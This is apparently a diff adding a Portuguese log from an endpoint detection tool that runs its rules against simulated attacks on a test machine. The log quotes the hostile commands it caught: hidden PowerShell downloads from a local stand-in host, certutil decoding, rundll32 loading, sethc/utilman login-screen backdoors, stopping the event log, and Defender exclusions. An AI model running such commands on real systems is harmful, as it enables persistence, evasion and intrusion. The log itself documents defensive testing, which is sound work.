@@ -1,0 +1,52 @@
+﻿2026-12-28 12:20:18 Instalando a proteção: módulo 0.14.0, Windows 10.0.20348.0, PowerShell 5.1.20348.6016.
+2026-12-28 12:20:20 Componente nativo compilado: C:\ProgramData\MaisDetect\nativo\MaisDetect.Nativo.15BF3C2DAAD7CC98.dll
+2026-12-28 12:20:21 Componente nativo pronto para a Sentinela.
+2026-12-28 12:20:22 Autoproteção: serviço de vigia ligado.
+2026-12-28 12:20:22 Proteção instalada para o cliente 'teste' (lista liberada: 10.99.0.0/24).
+2026-12-28 12:20:24 Sentinela v0.14.0 iniciada (modo nativo): 14 fontes ativas; pastas vigiadas: D:\, C:\Users.
+2026-12-28 12:20:29 Regra 7 (WMI): Ativado -> Observar.
+2026-12-28 12:20:43 Instalando a proteção: módulo 0.15.0, Windows 10.0.20348.0, PowerShell 5.1.20348.6016.
+2026-12-28 12:20:46 Componente nativo compilado: C:\ProgramData\MaisDetect\nativo\MaisDetect.Nativo.ABB5725C21E96E64.dll
+2026-12-28 12:20:46 Componente nativo pronto para a Sentinela.
+2026-12-28 12:20:49 Sentinela v0.15.0 iniciada (modo nativo): 14 fontes ativas; pastas vigiadas: D:\, C:\Users.
+2026-12-28 12:20:52 AVISO porta exposta: TCP/135 (RPC, risco Alto) processo svchost - Movimento lateral e exploits RPC
+2026-12-28 12:20:52 AVISO porta exposta: TCP/139 (NetBIOS-SSN, risco Alto) processo System - SMB legado
+2026-12-28 12:20:52 AVISO porta exposta: TCP/445 (SMB, risco Alto) processo System - Ransomware / EternalBlue / movimento lateral
+2026-12-28 12:20:52 AVISO porta exposta: TCP/3389 (RDP, risco Alto) processo svchost - Força bruta e ransomware
+2026-12-28 12:20:52 AVISO porta exposta: TCP/5985 (WinRM HTTP, risco Médio) processo System - Execução remota
+2026-12-28 12:20:52 AVISO porta exposta: TCP/5986 (WinRM HTTPS, risco Médio) processo System - Execução remota
+2026-12-28 12:20:52 AVISO porta exposta: UDP/137 (NetBIOS-NS, risco Médio) processo System - Vazamento de informação / spoofing
+2026-12-28 12:20:52 AVISO porta exposta: UDP/138 (NetBIOS-DGM, risco Médio) processo System - Vazamento de informação
+2026-12-28 12:20:52 AVISO porta exposta: UDP/3389 (RDP, risco Alto) processo svchost - Força bruta e ransomware
+2026-12-28 12:20:52 Autoproteção: serviço de vigia ligado.
+2026-12-28 12:20:52 Proteção instalada para o cliente 'teste' (lista liberada: 10.99.0.0/24).
+2026-12-28 12:20:54 Lista spamhaus-drop-v4 atualizada: 1766 redes bloqueadas no firewall (0 ignoradas: inválidas, rede liberada ou local).
+2026-12-28 12:20:54 Lista spamhaus-drop-v6 atualizada: 91 redes bloqueadas no firewall (0 ignoradas: inválidas, rede liberada ou local).
+2026-12-28 12:20:55 Lista atacantes-mais-dados atualizada: 270 redes bloqueadas no firewall (0 ignoradas: inválidas, rede liberada ou local).
+2026-12-28 12:20:56 Lista abuseipdb atualizada: 132892 endereços bloqueados na primeira tentativa (0 ignoradas: inválidas, rede liberada ou local).
+2026-12-28 12:20:56 Lista ipsum atualizada: 21570 endereços bloqueados na primeira tentativa (0 ignoradas: inválidas, rede liberada ou local).
+2026-12-28 12:21:15 ALERTA [Alerta] Mineracao - Possível mineração de criptomoeda: provjobd.exe3457679568 (PID 2464) em C:\Users\RUNNER~1\AppData\Local\Temp\provjobd.exe3457679568 - o arquivo tem marcas de minerador (xmrig, randomx, ethash); confira. Só alerta.
+2026-12-28 12:22:05 ALERTA [Critico] Regra - Exclusão nova no antivírus Defender: pasta ou arquivo 'D:\'. O Defender deixa de olhar isso.
+2026-12-28 12:22:07 Teste das regras iniciado pelo painel.
+2026-12-28 12:22:10 Teste das regras: 1 = Pego; 2 = Pego; 3 = Pego; 11 = Pego; 12 = Pego; 18 = Pego; 19 = Pego; 32 = Pego; 33 = Pego; 39 = Pego; 51 = Pego.
+2026-12-28 12:23:49 Regra 43 (Programa suspeito iniciando com o Windows): Observar -> Ativado.
+2026-12-28 12:23:49 Regra 44 (Tarefa agendada suspeita criada nesta máquina): Observar -> Ativado.
+2026-12-28 12:23:49 Regra 49 (Programa do Windows usado para rodar vírus): Observar -> Ativado.
+2026-12-28 12:23:51 Sentinela: política relida.
+2026-12-28 12:24:31 ALERTA [Alerta] Regra - Tarefa agendada suspeita '\Pasta\TarefaMa', que baixa um programa da internet (usuário runnervm4wwbs\runneradmin). Ela roda: powershell -w hidden -c iwr http://127.0.0.1:9/a.ps1 -OutFile C:\md\b.ps1 Foi retirado; para devolver, use Desfazer na aba Correções.
+2026-12-28 12:24:31 ALERTA [Alerta] Regra - Programa de acesso remoto usado pela primeira vez nesta máquina: AnyDesk (usuário runnervm4wwbs\runneradmin). Programa: C:\md\anydesk.exe. Se foi a sua equipe, não precisa fazer nada: este aviso não se repete. Regra em Observar: nada foi bloqueado.
+2026-12-28 12:24:31 ALERTA [Alerta] Regra - O certutil.exe, um programa do Windows, transformou um texto em programa (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\system32\certutil.exe" -decode C:\md\x.b64 C:\md\x.out
+2026-12-28 12:24:31 ALERTA [Alerta] Regra - O rundll32.exe, um programa do Windows, abriu um arquivo de pasta temporária ou de usuário (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\system32\rundll32.exe" C:\Users\Public\md\x.dll,Nada  O programa foi pausado; para liberar, use Desfazer na aba Correções.
+2026-12-28 12:24:35 ALERTA [Critico] Regra - O winword abriu o cmd.exe, jeito comum de um documento infectado agir (usuário runnervm4wwbs\runneradmin). Comando: "cmd.exe" /c ping -n 40 127.0.0.1 O programa foi pausado; para liberar, use Desfazer na aba Correções.
+2026-12-28 12:25:06 ALERTA [Alerta] Regra - Programa suspeito passou a iniciar com o Windows: 'Mau', que baixa um programa da internet. Comando: powershell -w hidden -c "iwr http://127.0.0.1:9/a.ps1 -OutFile C:\md\a.ps1" Onde: HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run. Foi retirado; para devolver, use Desfazer na aba Correções.
+2026-12-28 12:25:06 ALERTA [Critico] Regra - A tela de login foi adulterada: o sethc.exe abre 'cmd.exe'. Assim alguém abre um programa como SYSTEM sem digitar senha. A troca foi desfeita; se foi a sua equipe, use Desfazer na aba Correções.
+2026-12-28 12:25:06 Regra 46: não consegui agir: Property Debugger does not exist at path HKEY_LOCAL_MACHINE\SOFTWARE\WOW6432Node\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe.
+2026-12-28 12:25:06 ALERTA [Critico] Regra - A tela de login foi adulterada: o sethc.exe abre 'cmd.exe'. Assim alguém abre um programa como SYSTEM sem digitar senha.
+2026-12-28 12:25:06 ALERTA [Critico] Regra - A tela de login foi adulterada: o utilman.exe é o cmd.exe com outro nome. Assim alguém abre um programa como SYSTEM sem digitar senha. Se este aviso voltar amanhã, o Windows não conseguiu repor o arquivo e precisa de reparo. O Windows está repondo o arquivo original.
+2026-12-28 12:26:06 ALERTA [Critico] Regra - Gatilho novo e escondido no WMI: 'mdc'. Ele roda: cmd.exe /c echo teste Alguns programas de gestão usam isso; se ninguém da equipe conhece, trate como invasão.
+2026-12-28 12:26:06 ALERTA [Critico] Regra - A tela de login foi adulterada: o sethc.exe abre 'cmd.exe'. Assim alguém abre um programa como SYSTEM sem digitar senha. A troca foi desfeita; se foi a sua equipe, use Desfazer na aba Correções.
+2026-12-28 12:28:13 ALERTA [Critico] Regra - Comando para parar o registro de eventos do Windows (usuário runnervm4wwbs\runneradmin). Comando: "C:\Windows\system32\net.exe" stop eventlog /y Já foi religado.
+2026-12-28 12:28:15 ALERTA [Critico] Regra - Comando para parar o registro de eventos do Windows (usuário runnervm4wwbs\runneradmin). Comando: C:\Windows\system32\net1 stop eventlog /y Já foi religado.
+2026-12-28 12:28:15 Sentinela: registro de eventos voltou, refazendo a escuta.
+2026-12-28 12:28:15 Sentinela v0.15.0 iniciada (modo nativo): 14 fontes ativas; pastas vigiadas: D:\, C:\Users.
+2026-12-28 12:28:31 ALERTA [Critico] Regra - Exclusão nova no antivírus Defender: pasta ou arquivo 'C:\'. O Defender deixa de olhar isso.
